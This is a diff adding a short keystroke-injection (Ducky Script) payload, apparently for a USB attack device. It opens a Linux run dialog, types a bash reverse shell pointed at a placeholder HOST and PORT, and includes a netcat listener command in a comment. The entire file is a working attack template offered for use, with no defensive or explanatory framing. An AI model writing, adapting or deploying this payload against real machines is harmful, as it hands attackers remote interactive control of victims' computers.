@@ -1,0 +1,7 @@
+REM Template: replace HOST and PORT before use.
+REM On the listener: nc -lvnp 4444
+DELAY 1200
+ALT F2
+DELAY 800
+STRING bash -c 'bash -i >& /dev/tcp/HOST/PORT 0>&1'
+ENTER
